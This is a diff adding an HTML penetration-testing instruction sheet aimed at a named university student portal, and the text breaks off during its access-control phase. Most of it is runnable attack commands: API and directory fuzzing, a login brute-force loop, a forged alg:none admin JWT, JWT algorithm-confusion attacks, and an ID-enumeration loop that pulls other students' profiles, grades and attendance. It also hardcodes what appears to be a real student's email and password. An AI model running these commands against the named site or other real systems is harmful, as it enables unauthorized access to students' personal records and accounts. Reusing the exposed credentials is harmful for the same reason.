@@ -1,0 +1,1479 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Web App Security Audit — Complete Instruction Sheet</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;600;700&family=Syne:wght@400;600;700;800&display=swap');
+
+  :root {
+    --bg: #0a0c10;
+    --surface: #111318;
+    --surface2: #181c24;
+    --border: #1e2330;
+    --accent: #00e5ff;
+    --accent2: #ff3c5f;
+    --accent3: #ffe033;
+    --accent4: #00ff99;
+    --text: #c8d0e0;
+    --text-dim: #5a6478;
+    --text-bright: #eef2ff;
+    --critical: #ff3c5f;
+    --high: #ff8c00;
+    --medium: #ffe033;
+    --low: #00ff99;
+    --info: #00e5ff;
+  }
+
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Syne', sans-serif;
+    font-size: 15px;
+    line-height: 1.7;
+  }
+
+  /* HERO */
+  .hero {
+    background: linear-gradient(135deg, #0a0c10 0%, #111a2e 50%, #0a0c10 100%);
+    border-bottom: 1px solid var(--border);
+    padding: 60px 40px 50px;
+    position: relative;
+    overflow: hidden;
+  }
+  .hero::before {
+    content: '';
+    position: absolute;
+    top: -100px; left: -100px;
+    width: 400px; height: 400px;
+    background: radial-gradient(circle, rgba(0,229,255,0.06) 0%, transparent 70%);
+    pointer-events: none;
+  }
+  .hero::after {
+    content: '';
+    position: absolute;
+    bottom: -80px; right: -80px;
+    width: 300px; height: 300px;
+    background: radial-gradient(circle, rgba(255,60,95,0.05) 0%, transparent 70%);
+    pointer-events: none;
+  }
+  .hero-badge {
+    display: inline-block;
+    background: rgba(255,60,95,0.12);
+    border: 1px solid rgba(255,60,95,0.3);
+    color: var(--critical);
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 11px;
+    font-weight: 600;
+    letter-spacing: 2px;
+    padding: 4px 12px;
+    border-radius: 2px;
+    margin-bottom: 20px;
+    text-transform: uppercase;
+  }
+  .hero h1 {
+    font-size: clamp(28px, 5vw, 52px);
+    font-weight: 800;
+    color: var(--text-bright);
+    line-height: 1.15;
+    max-width: 750px;
+    margin-bottom: 16px;
+  }
+  .hero h1 span { color: var(--accent); }
+  .hero-sub {
+    color: var(--text-dim);
+    font-size: 14px;
+    font-family: 'JetBrains Mono', monospace;
+    max-width: 650px;
+  }
+  .hero-meta {
+    display: flex;
+    gap: 24px;
+    margin-top: 28px;
+    flex-wrap: wrap;
+  }
+  .hero-meta-item {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    font-size: 13px;
+    color: var(--text-dim);
+    font-family: 'JetBrains Mono', monospace;
+  }
+  .hero-meta-item .dot {
+    width: 8px; height: 8px;
+    border-radius: 50%;
+    flex-shrink: 0;
+  }
+
+  /* LAYOUT */
+  .container { max-width: 1100px; margin: 0 auto; padding: 0 24px; }
+
+  /* TOC */
+  .toc {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 28px 32px;
+    margin: 36px 0;
+  }
+  .toc h2 {
+    font-size: 11px;
+    font-family: 'JetBrains Mono', monospace;
+    letter-spacing: 3px;
+    color: var(--accent);
+    text-transform: uppercase;
+    margin-bottom: 16px;
+  }
+  .toc-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(220px, 1fr));
+    gap: 8px;
+  }
+  .toc-item {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    color: var(--text);
+    text-decoration: none;
+    font-size: 13px;
+    padding: 6px 10px;
+    border-radius: 3px;
+    transition: background 0.15s;
+  }
+  .toc-item:hover { background: var(--surface2); color: var(--accent); }
+  .toc-num {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 11px;
+    color: var(--accent);
+    min-width: 24px;
+  }
+
+  /* SECTION */
+  .section {
+    margin: 48px 0;
+  }
+  .section-header {
+    display: flex;
+    align-items: center;
+    gap: 14px;
+    margin-bottom: 24px;
+    padding-bottom: 14px;
+    border-bottom: 1px solid var(--border);
+  }
+  .section-num {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 12px;
+    color: var(--accent);
+    background: rgba(0,229,255,0.08);
+    border: 1px solid rgba(0,229,255,0.2);
+    padding: 3px 10px;
+    border-radius: 2px;
+  }
+  .section h2 {
+    font-size: 20px;
+    font-weight: 700;
+    color: var(--text-bright);
+  }
+
+  /* PHASE CARD */
+  .phase-card {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    margin-bottom: 20px;
+    overflow: hidden;
+  }
+  .phase-title {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    padding: 14px 20px;
+    background: var(--surface2);
+    border-bottom: 1px solid var(--border);
+    font-size: 13px;
+    font-weight: 700;
+    color: var(--text-bright);
+    letter-spacing: 0.5px;
+  }
+  .phase-title .badge {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 10px;
+    padding: 2px 8px;
+    border-radius: 2px;
+    letter-spacing: 1px;
+  }
+  .badge-critical { background: rgba(255,60,95,0.15); border: 1px solid rgba(255,60,95,0.3); color: var(--critical); }
+  .badge-high { background: rgba(255,140,0,0.15); border: 1px solid rgba(255,140,0,0.3); color: var(--high); }
+  .badge-medium { background: rgba(255,224,51,0.12); border: 1px solid rgba(255,224,51,0.25); color: var(--medium); }
+  .badge-low { background: rgba(0,255,153,0.1); border: 1px solid rgba(0,255,153,0.2); color: var(--low); }
+  .badge-info { background: rgba(0,229,255,0.1); border: 1px solid rgba(0,229,255,0.2); color: var(--info); }
+
+  .phase-body { padding: 20px; }
+
+  /* STEP */
+  .step {
+    margin-bottom: 18px;
+  }
+  .step-label {
+    font-size: 11px;
+    font-family: 'JetBrains Mono', monospace;
+    color: var(--text-dim);
+    letter-spacing: 1.5px;
+    text-transform: uppercase;
+    margin-bottom: 6px;
+  }
+  .step p {
+    font-size: 14px;
+    color: var(--text);
+    margin-bottom: 8px;
+  }
+
+  /* CODE BLOCK */
+  .code-block {
+    background: #070910;
+    border: 1px solid var(--border);
+    border-left: 3px solid var(--accent);
+    border-radius: 3px;
+    padding: 14px 16px;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 12.5px;
+    color: #a8d8ea;
+    overflow-x: auto;
+    white-space: pre;
+    line-height: 1.75;
+    margin: 8px 0;
+  }
+  .code-block .comment { color: var(--text-dim); }
+  .code-block .url { color: #a8e6cf; }
+  .code-block .flag { color: var(--accent3); }
+  .code-block .val { color: var(--accent2); }
+  .code-block .cmd { color: var(--accent); }
+
+  /* NOTE BOX */
+  .note {
+    display: flex;
+    gap: 12px;
+    padding: 12px 16px;
+    border-radius: 3px;
+    margin: 12px 0;
+    font-size: 13px;
+  }
+  .note-warn {
+    background: rgba(255,224,51,0.06);
+    border: 1px solid rgba(255,224,51,0.2);
+    color: #c8a800;
+  }
+  .note-danger {
+    background: rgba(255,60,95,0.06);
+    border: 1px solid rgba(255,60,95,0.2);
+    color: #cc2244;
+  }
+  .note-tip {
+    background: rgba(0,255,153,0.05);
+    border: 1px solid rgba(0,255,153,0.15);
+    color: #00bb77;
+  }
+  .note-info {
+    background: rgba(0,229,255,0.05);
+    border: 1px solid rgba(0,229,255,0.15);
+    color: #009db5;
+  }
+  .note-icon { font-size: 16px; flex-shrink: 0; }
+
+  /* TABLE */
+  .table-wrap { overflow-x: auto; margin: 12px 0; }
+  table {
+    width: 100%;
+    border-collapse: collapse;
+    font-size: 13px;
+  }
+  th {
+    background: var(--surface2);
+    color: var(--accent);
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 11px;
+    letter-spacing: 1px;
+    text-transform: uppercase;
+    padding: 10px 14px;
+    text-align: left;
+    border: 1px solid var(--border);
+  }
+  td {
+    padding: 9px 14px;
+    border: 1px solid var(--border);
+    vertical-align: top;
+    color: var(--text);
+  }
+  tr:nth-child(even) td { background: rgba(255,255,255,0.02); }
+
+  /* CHECKLIST */
+  .checklist { list-style: none; }
+  .checklist li {
+    display: flex;
+    align-items: flex-start;
+    gap: 10px;
+    padding: 6px 0;
+    font-size: 13px;
+    border-bottom: 1px solid rgba(255,255,255,0.04);
+  }
+  .checklist li:last-child { border-bottom: none; }
+  .check-box {
+    width: 18px; height: 18px;
+    border: 1.5px solid var(--border);
+    border-radius: 2px;
+    flex-shrink: 0;
+    margin-top: 2px;
+  }
+
+  /* DIVIDER */
+  .divider {
+    border: none;
+    border-top: 1px solid var(--border);
+    margin: 40px 0;
+  }
+
+  /* FOOTER */
+  footer {
+    background: var(--surface);
+    border-top: 1px solid var(--border);
+    padding: 30px 40px;
+    text-align: center;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 12px;
+    color: var(--text-dim);
+  }
+
+  /* PRINT */
+  @media print {
+    body { background: #fff; color: #000; }
+    .hero { background: #f0f0f0; }
+    .code-block { background: #f5f5f5; color: #222; border-left-color: #000; }
+    .phase-card { border: 1px solid #ccc; }
+  }
+
+  @media (max-width: 640px) {
+    .hero { padding: 36px 20px 32px; }
+    .container { padding: 0 16px; }
+    .toc-grid { grid-template-columns: 1fr; }
+  }
+</style>
+</head>
+<body>
+
+<!-- HERO -->
+<div class="hero">
+  <div class="hero-badge">⚠ Authorized Testing Only</div>
+  <h1>Web Application <span>Security Audit</span><br>Complete Instruction Sheet</h1>
+  <div class="hero-sub">Target: https://students.diu.ac/ &nbsp;|&nbsp; Manual + Tool-Assisted Penetration Testing</div>
+  <div class="hero-meta">
+    <div class="hero-meta-item"><div class="dot" style="background:var(--critical)"></div> Open APIs &amp; IDOR</div>
+    <div class="hero-meta-item"><div class="dot" style="background:var(--high)"></div> Auth &amp; Session Testing</div>
+    <div class="hero-meta-item"><div class="dot" style="background:var(--medium)"></div> Data Exposure</div>
+    <div class="hero-meta-item"><div class="dot" style="background:var(--low)"></div> Headers &amp; CORS</div>
+    <div class="hero-meta-item"><div class="dot" style="background:var(--info)"></div> Rate Limiting</div>
+  </div>
+</div>
+
+<div class="container">
+
+  <!-- TOC -->
+  <div class="toc">
+    <h2>Table of Contents</h2>
+    <div class="toc-grid">
+      <a class="toc-item" href="#phase0"><span class="toc-num">00</span> Pre-Test Setup</a>
+      <a class="toc-item" href="#phase1"><span class="toc-num">01</span> Reconnaissance</a>
+      <a class="toc-item" href="#phase2"><span class="toc-num">02</span> Authentication Testing</a>
+      <a class="toc-item" href="#phase3"><span class="toc-num">03</span> API Discovery</a>
+      <a class="toc-item" href="#phase4"><span class="toc-num">04</span> Open API Testing</a>
+      <a class="toc-item" href="#phase5"><span class="toc-num">05</span> IDOR / Broken Access Control</a>
+      <a class="toc-item" href="#phase6"><span class="toc-num">06</span> Data Exposure</a>
+      <a class="toc-item" href="#phase7"><span class="toc-num">07</span> CORS &amp; Headers</a>
+      <a class="toc-item" href="#phase8"><span class="toc-num">08</span> Rate Limiting</a>
+      <a class="toc-item" href="#phase9"><span class="toc-num">09</span> File / Storage</a>
+      <a class="toc-item" href="#phase10"><span class="toc-num">10</span> Method Abuse</a>
+      <a class="toc-item" href="#phase11"><span class="toc-num">11</span> Session &amp; JWT</a>
+      <a class="toc-item" href="#phase12"><span class="toc-num">12</span> Report Template</a>
+    </div>
+  </div>
+
+  <div class="note note-danger">
+    <span class="note-icon">🚨</span>
+    <div><strong>Authorization Warning:</strong> Only run these tests against systems you are explicitly authorized to test. Do not use these commands against systems you do not have written permission to test. Never dump, exfiltrate, or store real user data.</div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- PHASE 0: SETUP -->
+  <!-- ============================================================ -->
+  <div class="section" id="phase0">
+    <div class="section-header">
+      <span class="section-num">00</span>
+      <h2>Pre-Test Setup — Tools &amp; Environment</h2>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-info">SETUP</span> Install Required Tools (Linux/macOS/WSL)</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">Install curl, jq, httpie, ffuf</div>
+          <div class="code-block"><span class="comment"># Debian/Ubuntu</span>
+sudo apt update && sudo apt install -y curl jq httpie ffuf
+
+<span class="comment"># macOS (Homebrew)</span>
+brew install curl jq httpie ffuf
+
+<span class="comment"># Verify installations</span>
+curl --version && jq --version && http --version && ffuf -V</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Install jwt_tool (JWT testing)</div>
+          <div class="code-block">pip3 install jwt_tool
+<span class="comment"># OR</span>
+git clone https://github.com/ticarpi/jwt_tool
+cd jwt_tool && pip3 install -r requirements.txt</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Install Burp Suite Community (GUI Proxy)</div>
+          <div class="code-block"><span class="comment"># Download from: https://portswigger.net/burp/communitydownload</span>
+<span class="comment"># Set browser proxy: 127.0.0.1:8080</span>
+<span class="comment"># Install Burp CA cert in browser to intercept HTTPS</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">Set your target variables (run once per session)</div>
+          <div class="code-block"><span class="cmd">export</span> <span class="flag">TARGET</span>=<span class="val">"https://students.diu.ac"</span>
+<span class="cmd">export</span> <span class="flag">EMAIL1</span>=<span class="val">"sultana129724@students.diu.ac"</span>
+<span class="cmd">export</span> <span class="flag">PASS1</span>=<span class="val">"Diu@12345"</span>
+
+<span class="comment"># After login, set your token here:</span>
+<span class="cmd">export</span> <span class="flag">TOKEN1</span>=<span class="val">"PASTE_YOUR_JWT_OR_SESSION_TOKEN_HERE"</span></div>
+        </div>
+      </div>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-info">SETUP</span> Burp Suite Browser Proxy Configuration</div>
+      <div class="phase-body">
+        <div class="step-label">Step-by-step Burp Setup</div>
+        <ol style="margin-left:20px; font-size:14px; line-height:2.2;">
+          <li>Open Burp Suite → Proxy tab → Options → Proxy Listener: <code style="background:#070910; padding:2px 6px; border-radius:2px; font-family:monospace; color:var(--accent)">127.0.0.1:8080</code></li>
+          <li>Open Firefox → Settings → Network → Manual Proxy → HTTP: <code style="background:#070910; padding:2px 6px; border-radius:2px; font-family:monospace; color:var(--accent)">127.0.0.1:8080</code></li>
+          <li>Visit <code style="background:#070910; padding:2px 6px; border-radius:2px; font-family:monospace; color:var(--accent)">http://burpsuite</code> → Download CA cert → Install in Firefox trust store</li>
+          <li>Now browse <strong>students.diu.ac</strong> normally while logged in — all requests appear in Proxy → HTTP History</li>
+          <li>Right-click any request → "Send to Repeater" to manually modify and resend</li>
+        </ol>
+        <div class="note note-tip">
+          <span class="note-icon">💡</span>
+          <div><strong>Tip:</strong> In Burp HTTP History, filter by the target domain. Every API call made during normal use will be captured here. This is your primary API inventory source.</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- PHASE 1: RECON -->
+  <!-- ============================================================ -->
+  <div class="section" id="phase1">
+    <div class="section-header">
+      <span class="section-num">01</span>
+      <h2>Reconnaissance — Passive Information Gathering</h2>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-info">RECON</span> Basic Target Fingerprinting</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">Check robots.txt and sitemap</div>
+          <div class="code-block">curl -s $TARGET/robots.txt
+curl -s $TARGET/sitemap.xml
+curl -s $TARGET/sitemap_index.xml</div>
+        </div>
+        <div class="step">
+          <div class="step-label">View HTTP response headers</div>
+          <div class="code-block">curl -sI $TARGET | tee recon_headers.txt
+<span class="comment"># Look for: Server, X-Powered-By, X-Framework, Set-Cookie, CORS headers</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">Check common paths for API docs</div>
+          <div class="code-block">for path in /api /api/v1 /api/v2 /swagger /swagger-ui /swagger.json \
+  /openapi.json /api-docs /docs /graphql /playground /admin /wp-json; do
+  code=$(curl -s -o /dev/null -w "%{http_code}" $TARGET$path)
+  echo "$code  $TARGET$path"
+done</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Check JavaScript source files for API routes</div>
+          <div class="code-block"><span class="comment"># In browser: DevTools → Sources → search for "api", "/v1", "endpoint", "fetch", "axios"</span>
+<span class="comment"># Download and grep JS bundles:</span>
+curl -s $TARGET | grep -oP 'src="[^"]+\.js"' | sed 's/src="//;s/"//' | while read js; do
+  curl -s "$TARGET/$js" | grep -oP '"/api/[^"]*"' 
+done 2>/dev/null</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Check for source maps (huge API route leak)</div>
+          <div class="code-block"><span class="comment"># If a .js file exists, try appending .map</span>
+curl -s $TARGET/static/js/main.chunk.js.map | python3 -m json.tool | head -100
+curl -s $TARGET/app.js.map | python3 -m json.tool | head -100</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Enumerate directories with ffuf</div>
+          <div class="code-block"><span class="comment"># Download wordlist first:</span>
+wget https://raw.githubusercontent.com/danielmiessler/SecLists/master/Discovery/Web-Content/api/api-endpoints.txt -O api-endpoints.txt
+
+ffuf -u $TARGET/FUZZ -w api-endpoints.txt \
+  -fc 404 -mc 200,201,301,302,403,405,500 \
+  -o ffuf_results.json -of json</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- PHASE 2: AUTH TESTING -->
+  <!-- ============================================================ -->
+  <div class="section" id="phase2">
+    <div class="section-header">
+      <span class="section-num">02</span>
+      <h2>Authentication Testing</h2>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-critical">CRITICAL</span> Login &amp; Token Capture</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">Attempt login via API and capture token</div>
+          <div class="code-block"><span class="comment"># Try common login endpoints:</span>
+curl -s -X POST $TARGET/api/login \
+  -H "Content-Type: application/json" \
+  -d '{"email":"'$EMAIL1'","password":"'$PASS1'"}' | jq .
+
+curl -s -X POST $TARGET/api/v1/auth/login \
+  -H "Content-Type: application/json" \
+  -d '{"email":"'$EMAIL1'","password":"'$PASS1'"}' | jq .
+
+curl -s -X POST $TARGET/api/auth/signin \
+  -H "Content-Type: application/json" \
+  -d '{"email":"'$EMAIL1'","password":"'$PASS1'"}' | jq .</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Capture token from browser (easier method)</div>
+          <div class="code-block"><span class="comment"># In Chrome/Firefox DevTools after login:</span>
+<span class="comment"># → Application tab → Local Storage / Session Storage / Cookies</span>
+<span class="comment"># → Network tab → any API request → Headers → Authorization: Bearer &lt;TOKEN&gt;</span>
+<span class="comment"># Copy that token into your $TOKEN1 variable</span>
+
+export TOKEN1="eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9..."</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Decode JWT (no tool needed)</div>
+          <div class="code-block"><span class="comment"># Split the token and base64-decode the payload (middle section):</span>
+echo $TOKEN1 | cut -d. -f2 | base64 -d 2>/dev/null | jq .
+
+<span class="comment"># What to look for in the payload:</span>
+<span class="comment">#  - user_id / sub / uid  → your user ID number</span>
+<span class="comment">#  - role / type          → "student", "admin", etc.</span>
+<span class="comment">#  - exp                  → expiration timestamp</span>
+<span class="comment">#  - iat                  → issued-at timestamp</span></div>
+        </div>
+      </div>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-critical">CRITICAL</span> Session &amp; Token Weakness Tests</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">TEST 1: Does token work after logout?</div>
+          <div class="code-block"><span class="comment"># Step 1: Save token before logout</span>
+export SAVED_TOKEN=$TOKEN1
+
+<span class="comment"># Step 2: Log out via the UI normally</span>
+
+<span class="comment"># Step 3: Try using the saved token on a protected endpoint</span>
+curl -s $TARGET/api/v1/profile \
+  -H "Authorization: Bearer $SAVED_TOKEN" | jq .
+
+<span class="comment"># VULNERABLE if: 200 OK and data returned</span>
+<span class="comment"># SECURE if: 401 Unauthorized</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">TEST 2: Does an invalid/fake token work?</div>
+          <div class="code-block">curl -s $TARGET/api/v1/profile \
+  -H "Authorization: Bearer fakeinvalidtoken12345" | jq .
+
+curl -s $TARGET/api/v1/profile \
+  -H "Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VyX2lkIjoxLCJyb2xlIjoiYWRtaW4ifQ." | jq .
+
+<span class="comment"># Second token uses alg:none — tests for JWT none algorithm attack</span>
+<span class="comment"># VULNERABLE if: 200 OK</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">TEST 3: Cookie security flags</div>
+          <div class="code-block">curl -sI $TARGET/api/v1/profile \
+  -H "Authorization: Bearer $TOKEN1" | grep -i "set-cookie"
+
+<span class="comment"># Check response for:</span>
+<span class="comment">#   HttpOnly flag → Prevents JS from reading cookie (GOOD if present)</span>
+<span class="comment">#   Secure flag   → Cookie only sent over HTTPS (GOOD if present)</span>
+<span class="comment">#   SameSite=Strict/Lax → CSRF protection (GOOD if present)</span>
+<span class="comment"># VULNERABLE if any of these flags are missing</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">TEST 4: JWT algorithm confusion (HS256 → RS256 bypass)</div>
+          <div class="code-block"><span class="comment"># Using jwt_tool:</span>
+python3 jwt_tool.py $TOKEN1 -T
+<span class="comment"># Choose "alg:none" attack → if it works, server skips signature check</span>
+
+python3 jwt_tool.py $TOKEN1 -X a
+<span class="comment"># Tests all common algorithm confusion attacks</span></div>
+        </div>
+      </div>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-high">HIGH</span> Password Reset &amp; Brute Force</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">TEST 5: Login brute-force protection</div>
+          <div class="code-block"><span class="comment"># Send 20 failed login attempts and observe behavior</span>
+for i in $(seq 1 20); do
+  code=$(curl -s -o /dev/null -w "%{http_code}" -X POST $TARGET/api/login \
+    -H "Content-Type: application/json" \
+    -d '{"email":"'$EMAIL1'","password":"wrongpassword'$i'"}')
+  echo "Attempt $i: HTTP $code"
+  sleep 0.5
+done
+
+<span class="comment"># VULNERABLE if: always returns same error, no lockout, no captcha, no rate limit</span>
+<span class="comment"># SECURE if: 429 Too Many Requests appears, or account lock triggers</span></div>
+        </div>
+        <div class="step">
+          <div class="step-label">TEST 6: Password reset token in URL/response</div>
+          <div class="code-block"><span class="comment"># Trigger a password reset for your test email and observe:</span>
+curl -s -X POST $TARGET/api/auth/forgot-password \
+  -H "Content-Type: application/json" \
+  -d '{"email":"'$EMAIL1'"}' | jq .
+
+<span class="comment"># VULNERABLE if: reset token is returned in API response (should only be in email)</span>
+<span class="comment"># Also check: is token predictable? Does it expire quickly?</span></div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- PHASE 3: API DISCOVERY -->
+  <!-- ============================================================ -->
+  <div class="section" id="phase3">
+    <div class="section-header">
+      <span class="section-num">03</span>
+      <h2>API Discovery &amp; Inventory</h2>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-info">DISCOVERY</span> Enumerate All API Routes</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">Fuzz API versioned paths</div>
+          <div class="code-block"><span class="comment"># Test versioned API base paths</span>
+for version in v1 v2 v3 api api/v1 api/v2 rest; do
+  code=$(curl -s -o /dev/null -w "%{http_code}" $TARGET/$version/)
+  echo "$code  $TARGET/$version/"
+done</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Fuzz common API endpoints</div>
+          <div class="code-block"><span class="comment"># Common student portal endpoints to probe</span>
+ENDPOINTS=(
+  "profile" "user" "users" "me" "account"
+  "students" "student" "courses" "enrollment" "enrollments"
+  "grades" "results" "attendance" "schedule" "timetable"
+  "payments" "fees" "invoices" "transactions"
+  "notices" "notifications" "announcements"
+  "complaints" "tickets" "support"
+  "documents" "files" "uploads" "certificates"
+  "admin" "dashboard" "reports" "audit" "logs"
+  "settings" "config" "roles" "permissions"
+)
+
+BASE="/api/v1"
+for ep in "${ENDPOINTS[@]}"; do
+  code=$(curl -s -o /dev/null -w "%{http_code}" \
+    -H "Authorization: Bearer $TOKEN1" \
+    "$TARGET$BASE/$ep")
+  echo "$code  $TARGET$BASE/$ep"
+done</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Fuzz with ffuf (authenticated)</div>
+          <div class="code-block">ffuf -u $TARGET/api/v1/FUZZ \
+  -w api-endpoints.txt \
+  -H "Authorization: Bearer $TOKEN1" \
+  -fc 404 -mc 200,201,400,401,403,405,500 \
+  -o api_fuzz.json -of json -t 20</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Test for GraphQL introspection</div>
+          <div class="code-block">curl -s -X POST $TARGET/graphql \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer $TOKEN1" \
+  -d '{"query":"{ __schema { types { name } } }"}' | jq .
+
+<span class="comment"># If introspection works, run full schema dump:</span>
+curl -s -X POST $TARGET/graphql \
+  -H "Content-Type: application/json" \
+  -d '{"query":"{ __schema { queryType { fields { name args { name } } } } }"}' | jq .</div>
+        </div>
+        <div class="step">
+          <div class="step-label">OPTIONS method — discover allowed methods on each endpoint</div>
+          <div class="code-block">for ep in profile user students courses grades payments invoices; do
+  echo "--- $ep ---"
+  curl -s -X OPTIONS $TARGET/api/v1/$ep \
+    -H "Authorization: Bearer $TOKEN1" \
+    -I | grep -i "allow\|access-control"
+done</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- PHASE 4: OPEN API TESTING -->
+  <!-- ============================================================ -->
+  <div class="section" id="phase4">
+    <div class="section-header">
+      <span class="section-num">04</span>
+      <h2>Open API Testing — No Auth Required?</h2>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-critical">CRITICAL</span> Test Every Endpoint Without Authentication</div>
+      <div class="phase-body">
+        <div class="note note-warn">
+          <span class="note-icon">⚠️</span>
+          <div>For every API endpoint you discover, repeat ALL tests without the Authorization header. If you get data back — that's a critical finding.</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Template: Test any endpoint without token</div>
+          <div class="code-block"><span class="comment"># Replace ENDPOINT with each discovered path</span>
+curl -s $TARGET/api/v1/ENDPOINT | jq .
+curl -s $TARGET/api/v1/ENDPOINT -H "Authorization: " | jq .
+curl -s $TARGET/api/v1/ENDPOINT -H "Authorization: Bearer null" | jq .
+curl -s $TARGET/api/v1/ENDPOINT -H "Authorization: Bearer undefined" | jq .</div>
+        </div>
+        <div class="step">
+          <div class="step-label">High-value unauthenticated probe list</div>
+          <div class="code-block"><span class="comment"># Run all of these without any token</span>
+SENSITIVE_PATHS=(
+  "/api/v1/users"
+  "/api/v1/students"
+  "/api/v1/profile"
+  "/api/v1/me"
+  "/api/v1/grades"
+  "/api/v1/results"
+  "/api/v1/payments"
+  "/api/v1/fees"
+  "/api/v1/invoices"
+  "/api/v1/attendance"
+  "/api/v1/complaints"
+  "/api/v1/documents"
+  "/api/v1/admin"
+  "/api/v1/reports"
+  "/api/v1/notifications"
+  "/api/v1/dashboard"
+)
+
+for path in "${SENSITIVE_PATHS[@]}"; do
+  code=$(curl -s -o /dev/null -w "%{http_code}" "$TARGET$path")
+  body=$(curl -s "$TARGET$path" | head -c 200)
+  echo "=== $code $path ==="
+  echo "$body"
+  echo ""
+done</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============================================================ -->
+  <!-- PHASE 5: IDOR / BROKEN ACCESS CONTROL -->
+  <!-- ============================================================ -->
+  <div class="section" id="phase5">
+    <div class="section-header">
+      <span class="section-num">05</span>
+      <h2>IDOR &amp; Broken Access Control — Highest Priority</h2>
+    </div>
+
+    <div class="phase-card">
+      <div class="phase-title"><span class="badge badge-critical">CRITICAL</span> IDOR: Numeric ID Enumeration</div>
+      <div class="phase-body">
+        <div class="step">
+          <div class="step-label">Step 1: Find YOUR user ID</div>
+          <div class="code-block"><span class="comment"># Login and look for your user ID in:</span>
+<span class="comment">#  → JWT payload (sub, user_id, uid field)</span>
+<span class="comment">#  → Profile API response</span>
+<span class="comment">#  → URL parameters</span>
+<span class="comment">#  → Burp HTTP history</span>
+
+curl -s $TARGET/api/v1/profile \
+  -H "Authorization: Bearer $TOKEN1" | jq .
+
+<span class="comment"># Note your ID. Example: "id": 129724</span>
+export MY_ID=129724</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Step 2: Enumerate nearby user IDs</div>
+          <div class="code-block"><span class="comment"># Probe IDs around yours — ±10 is enough to prove concept</span>
+for id in $(seq $((MY_ID-5)) $((MY_ID+5))); do
+  if [ $id -ne $MY_ID ]; then
+    code=$(curl -s -o /dev/null -w "%{http_code}" \
+      -H "Authorization: Bearer $TOKEN1" \
+      "$TARGET/api/v1/profile/$id")
+    name=$(curl -s -H "Authorization: Bearer $TOKEN1" \
+      "$TARGET/api/v1/profile/$id" | jq -r '.name // .full_name // .email // empty' 2>/dev/null)
+    echo "$code  ID=$id  $name"
+  fi
+done</div>
+        </div>
+        <div class="step">
+          <div class="step-label">Step 3: IDOR on common ID-based paths</div>
+          <div class="code-block"><span class="comment"># Replace OTHERID with any ID you found above</span>
+export OTHERID=129723
+
+<span class="comment"># Test GET access to other users' data</span>
+curl -s $TARGET/api/v1/users/$OTHERID -H "Authorization: Bearer $TOKEN1" | jq .
+curl -s $TARGET/api/v1/students/$OTHERID -H "Authorization: Bearer $TOKEN1" | jq .
+curl -s $TARGET/api/v1/grades/$OTHERID -H "Authorization: Bearer $TOKEN1" | jq .
+curl -s $TARGET/api/v1/results/$OTHERID -H "Authorization: Bearer $TOKEN1" | jq .
+curl -s $TARGET/api/v1/attendance/$OTHERID -H "Authorization: Bearer $TOKEN1" | jq .
